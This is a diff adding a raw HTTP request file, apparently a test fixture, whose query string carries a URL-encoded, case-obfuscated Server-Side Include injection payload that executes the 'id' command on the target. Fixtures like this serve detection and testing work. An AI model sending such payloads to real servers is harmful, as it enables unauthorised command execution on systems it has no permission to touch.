@@ -1,0 +1,4 @@
+GET /a?q=<!--%23eXeC%20cMd%3D"Id"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
